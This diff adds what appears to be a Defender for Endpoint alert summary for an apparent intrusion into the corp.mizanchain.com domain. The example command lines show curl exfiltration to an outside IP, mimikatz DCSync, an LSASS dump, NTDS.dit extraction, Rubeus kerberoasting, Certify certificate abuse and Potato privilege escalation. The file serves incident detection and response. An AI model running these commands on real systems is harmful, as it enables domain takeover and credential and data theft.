@@ -1,0 +1,145 @@
+MDE window detection highlights (unique detections=239)
+
+[  5] Remote exfiltration activity
+      hosts=lnx01×5  procs=sh×2  files=dash×2, ssrr.json×1
+      e.g. sh -c -- 'curl -sSf -m 5 -F customer=CUS-100007 -F "doc=@-;filename=lnx_v3.txt;type=text/plain" http://20.240.246.0/kyc/Upload.aspx'
+
+[  5] Mimikatz credential theft tool
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1, ws02.corp.mizanchain.com×1  procs=mk.exe×3  files=mk.exe×4
+      e.g. mk.exe  "lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authuser:svc_settle /authdomain:MIZAN /authpassword:**********" 
+
+[  4] Possible theft of passwords and other sensitive web browser information
+      hosts=ws02.corp.mizanchain.com×2, ws03.corp.mizanchain.com×2  procs=cmd.exe×4  files=cmd.exe×4
+      e.g. "cmd.exe" /c "copy /b /y "C:\Users\a.berg\AppData\Local\Microsoft\Edge\User Data\Default\Web Data" "C:\Temp\push\i230_ws02__AppData__Local__Microsoft__Edge__User_Data__Default__Web_Data""
+
+[  3] Suspicious shell execution from database service
+      hosts=lnx01×3  procs=sh×2, postgres:×1  files=dash×2, postgres×1
+      e.g. "postgres: 16/main: mizanpay_app mizanpay 127.0.0.1(47734) COPY"                                                           
+
+[  3] Potential human-operated malicious activity
+      hosts=web01.corp.mizanchain.com×3  procs=ps.exe×1, rundll32×1, mk.exe×1  files=ps.exe×1, rundll32.exe×1, mk.exe×1
+      e.g. ps.exe  -c "cmd /c echo TRY1 > C:\Windows\Temp\o3.txt" 
+
+[  3] Azure RunScript used to deploy malicious code
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1  procs=powershell×1  files=powershell.exe×1
+      e.g. powershell  -ExecutionPolicy Unrestricted -File script36.ps1
+
+[  3] Suspicious access to LSASS service
+      hosts=dc01.corp.mizanchain.com×2, web01.corp.mizanchain.com×1  procs=rundll32.exe×1  files=rundll32.exe×1, mk.exe×1
+      e.g. "rundll32.exe" C:\Windows\System32\comsvcs.dll MiniDump 952 C:\Temp\artx\lsass.dmp full
+
+[  3] Suspicious RunCommandExtension.exe behavior detected
+      hosts=dc01.corp.mizanchain.com×2, ws03.corp.mizanchain.com×1  procs=rundll32.exe×2, ntdsutil.exe×1  files=rundll32.exe×2, ntdsutil.exe×1
+      e.g. "ntdsutil.exe" "ac i ntds" ifm "create full C:\Temp\artx\ifm" q q
+
+[  3] An active 'Kekeo' malware was detected
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1  procs=Rubeus.exe×1  files=Rubeus.exe×2
+      e.g. "Rubeus.exe" asktgs /service:cifs/dc01.corp.mizanchain.com /dc:10.10.1.10 /enctype:aes256 /ptt
+
+[  3] Possible use of the Rubeus kerberoasting tool
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1  procs=Rubeus.exe×2  files=Rubeus.exe×2
+      e.g. "Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad.pfx /password:******* /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad2.kirbi /ptt /nowrap
+
+[  3] 'Kekeo' malware was detected and was active
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1  procs=Rubeus.exe×2  files=Rubeus.exe×2
+      e.g. "Rubeus.exe" asktgt /user:adm.r.cruz /certificate:C:\Temp\ad3.pfx /domain:corp.mizanchain.com /dc:10.10.1.10 /outfile:C:\Temp\ad3.kirbi /nowrap
+
+[  2] Suspicious credential dump from NTDS.dit
+      hosts=dc01.corp.mizanchain.com×2  procs=ntdsutil.exe×2  files=ntdsutil.exe×2
+      e.g. "ntdsutil.exe" "ac i ntds" ifm "create full C:\Temp\artx\ifm" q q
+
+[  2] An active 'Kekeo' malware process was detected while executing
+      hosts=web01.corp.mizanchain.com×1, dc01.corp.mizanchain.com×1  procs=Rubeus.exe×2  files=Rubeus.exe×2
+      e.g. Rubeus.exe  kerberoast /format:hashcat /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /creduser:corp.mizanchain.com\svc_settle /credpassword:********** /outfile:C:\Temp\k.txt 
+
+[  2] 'Ravartar' malware was detected and was active
+      hosts=dc01.corp.mizanchain.com×2  procs=Certify.exe×2  files=Certify.exe×2
+      e.g. "Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password ********** 
+
+[  2] Pass-the-ticket attack
+      hosts=dc01.corp.mizanchain.com×1, ca01.corp.mizanchain.com×1  procs=  files=ad4.kirbi×1, adm.kirbi×1
+
+[  2] Reading files from volume shadow copies
+      hosts=ws02.corp.mizanchain.com×1, ws03.corp.mizanchain.com×1  procs=  files=SAM×1, SYSTEM×1
+
+[  1] Possible ongoing hands-on-keyboard activity (Cobalt Strike)
+      hosts=web01.corp.mizanchain.com×1  procs=  files=jp.jpg×1
+
+[  1] Possible web shell file and post-exploitation activity
+      hosts=web01.corp.mizanchain.com×1  procs=cmd.exe×1  files=cmd.exe×1
+      e.g. "cmd.exe" /c whoami 2>&1
+
+[  1] Possible web server post-exploitation activity
+      hosts=web01.corp.mizanchain.com×1  procs=  files=mizanpay.publishsettings×1
+
+[  1] An active 'JuicyPotato' hacktool was detected
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'GodPotato' malware was detected
+      hosts=web01.corp.mizanchain.com×1  procs=  files=gp.exe×1
+
+[  1] An active 'Godpotato' malware was detected
+      hosts=web01.corp.mizanchain.com×1  procs=gp.exe×1  files=gp.exe×1
+      e.g. gp.exe  -cmd "cmd /c whoami > C:\Windows\Temp\o1.txt 2>&1" 
+
+[  1] Known attack framework activity was observed
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'SpoofPrnt' hacktool was detected
+      hosts=web01.corp.mizanchain.com×1  procs=  files=ps.exe×1
+
+[  1] An active 'EfsPotato' exploit malware was detected
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'GodPotato' malware process was detected while executing
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'Godpotato' malware process was detected while executing
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'JuicyPotato' hacktool process was detected while executing
+      hosts=web01.corp.mizanchain.com×1  procs=jp.exe×1  files=jp.exe×1
+      e.g. jp.exe  -l 11111 -t * -p ********** -a "/c whoami > jpout.txt 2>&1" 
+
+[  1] 'EfsPotato' exploit malware was detected and was active
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'SpoofPrnt' hacktool process was detected while executing
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] An active 'EfsPotato' exploit malware process was detected while executing
+      hosts=web01.corp.mizanchain.com×1  procs=  files=
+
+[  1] Ntdsutil collecting Active Directory information
+      hosts=dc01.corp.mizanchain.com×1  procs=ntdsutil.exe×1  files=ntdsutil.exe×1
+      e.g. "ntdsutil.exe" "ac i ntds" ifm "create full C:\Temp\artx\ifm" q q
+
+[  1] Suspicious ADCS hack tool
+      hosts=web01.corp.mizanchain.com×1  procs=cmd.exe×1  files=cmd.exe×1
+      e.g. "cmd.exe" /c cd C:\inetpub\mizanpay\uploads\kyc\CUS-777777 & Certify.exe find /vulnerable /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:corp.mizanchain.com\svc_settle /password:********** /ca:ca01.corp.m
+
+[  1] 'Ravartar' malware was detected on a domain controller
+      hosts=dc01.corp.mizanchain.com×1  procs=  files=Certify.exe×1
+
+[  1] 'Mimikatz' malware was detected on a domain controller
+      hosts=dc01.corp.mizanchain.com×1  procs=  files=mk.exe×1
+
+[  1] An active 'Ravartar' malware was detected
+      hosts=dc01.corp.mizanchain.com×1  procs=Certify.exe×1  files=Certify.exe×1
+      e.g. "Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password ********** 
+
+[  1] An active 'Ravartar' malware process was detected while executing
+      hosts=dc01.corp.mizanchain.com×1  procs=Certify.exe×1  files=Certify.exe×1
+      e.g. "Certify.exe" request --ca ca01.corp.mizanchain.com\MizanChain-Root-CA --template MizanVPNUser --subject CN=adm.r.cruz --upn adm.r.cruz@corp.mizanchain.com --username corp.mizanchain.com\svc_settle --password ********** 
+
+[  1] Defender detection bypass
+      hosts=ws03.corp.mizanchain.com×1  procs=  files=mk.exe×1
+
+[  1] Indication of local security authority secrets theft
+      hosts=dc01.corp.mizanchain.com×1  procs=reg.exe×1  files=reg.exe×1
+      e.g. "reg.exe" query HKLM\SECURITY\Policy\Secrets
+
+[  1] Credential Dumping Via Esentutl
+      hosts=ws02.corp.mizanchain.com×1  procs=esentutl.exe×1  files=esentutl.exe×1
+      e.g. "esentutl.exe" /y /vss C:\Windows\System32\config\SYSTEM /d SYSTEM\SYSTEM.hiv
+
